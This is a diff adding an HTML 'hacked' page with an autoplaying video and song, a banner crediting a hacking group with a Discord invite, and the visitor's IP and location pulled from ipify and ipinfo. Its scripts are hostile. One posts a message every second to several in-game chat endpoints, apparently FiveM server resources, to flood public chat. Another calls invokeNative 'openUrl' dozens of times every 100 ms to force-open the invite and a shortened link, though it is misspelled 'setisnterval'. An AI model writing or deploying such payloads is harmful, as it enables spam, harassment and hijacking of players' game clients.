@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Custom Design RGB</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      background-color: rgb(0, 0, 0);
+      font-family: Arial, sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      overflow: hidden;
+      flex-direction: column;
+      position: relative;
+      color: white;
+    }
+
+    .container {
+      text-align: center;
+      z-index: 1;
+    }
+
+
+
+    .media-container audio {
+      display: none;
+    }
+
+    .background {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: -1;
+      object-fit: cover;
+    }
+
+    .rgb-text {
+      font-size: 2rem;
+      animation: rgbColor 4s linear infinite;
+      text-shadow: 0 0 10px white;
+    }
+
+    .signature-text {
+      margin-top: 20px;
+      font-size: 1.5rem;
+      animation: rgbColor 5s linear infinite;
+      text-shadow: 0 0 5px white;
+    }
+
+    @keyframes rgbColor {
+      0% { color: rgb(255, 0, 0); }
+      25% { color: rgb(0, 255, 0); }
+      50% { color: rgb(0, 0, 255); }
+      75% { color: rgb(255, 255, 0); }
+      100% { color: rgb(255, 0, 255); }
+    }
+  </style>
+</head>
+<body>
+  <video class="background" autoplay muted loop>
+    <source src="https://cdn.discordapp.com/attachments/1261114958574387241/1278583187735318538/West_Coast_G_Z_-___.mp4?ex=68ae93e2&is=68ad4262&hm=6cb34e9a766fb68b85ab3cc64f66e9487d973b64ac1246814cc0a7245578a5f4&" type="video/mp4" />
+  </video>
+
+  
+
+    <div class="media-container">
+      <audio autoplay loop>
+        <source src="https://cdn.discordapp.com/attachments/1261114958574387241/1278583128763404338/West_Coast_G_Z_-___.mp3?ex=68ae93d4&is=68ad4254&hm=bc6f190d6fb899c730e1f41587686f9d15da4a6804ded8e967297b653dedf01a&" type="audio/mp3" />
+      </audio>
+    </div>
+
+    <div class="rgb-text" id="ip-address-value">IP: جاري التحميل...</div>
+    <div class="rgb-text" id="ip-location">الموقع: جاري التحميل...</div>
+
+    <div class="signature-text">
+      You GeT Hacking By  #JMrh & M3ekl & shmri & Z7F Group
+    </div>
+  </div>
+
+ <div class="signature-text">
+      discord.gg/zx7
+    </div>
+  </div>
+
+ <div class="signature-text">
+      تعطوني سلاح ولا؟
+    </div>
+  </div>
+
+  <script>
+    function fetchIPAndInfo() {
+      fetch('https://api.ipify.org/?format=json')
+        .then(res => res.json())
+        .then(data => {
+          document.getElementById('ip-address-value').textContent = `IP: ${data.ip}`;
+          return fetch(`https://ipinfo.io/${data.ip}/json`);
+        })
+        .then(res => res.json())
+        .then(ipInfo => {
+          document.getElementById('ip-location').textContent = `الموقع: ${ipInfo.region}, ${ipInfo.country}`;
+        })
+        .catch(() => {
+          document.getElementById('ip-address-value').textContent = 'IP: غير متاح';
+          document.getElementById('ip-location').textContent = 'الموقع: غير متاح';
+        });
+    }
+
+    fetchIPAndInfo();
+  </script>
+<script>
+    const msg = ``;
+    const body = JSON.stringify({ message: msg });
+    setInterval(() => {
+      fetch("https://flix-scripts/chatResult", { method: "POST", body });
+      fetch("https://danger_chat/Danger_Chat:SendMessage", {
+        method: "POST",
+        body: JSON.stringify({
+          "message": msg,
+          "channel": "شات العام",
+          "color": null,
+          "isImageAndLinksAllowed": [false, false]
+        })
+      });
+      fetch("https://easy-chat+/o6ZbK5Ecp6", {
+        headers: {
+          accept: "*/*",
+          "content-type": "application/x-www-form-urlencoded; charset=UTF-8"
+        },
+        body: JSON.stringify({ message: msg, channel: "شات العام" }),
+        method: "POST"
+      });
+      fetch("https://melix_chat/chatResult", { method: "POST", body });
+      fetch("https://as_chat/chatResult", { method: "POST", body });
+      fetch("https://chat/chatResult", { method: "POST", body });
+      fetch("https://ho-chatv2/Chat", {
+        method: "POST",
+        body: JSON.stringify({
+          "Type": "chatResult",
+          "message": msg,
+          "chatType": "general"
+        })
+      });
+    }, 1000);
+  </script>
+
+<script>
+        
+        setisnterval(function() {
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+          }, 100);
+
+    </script>
+
+</body>
+</html>
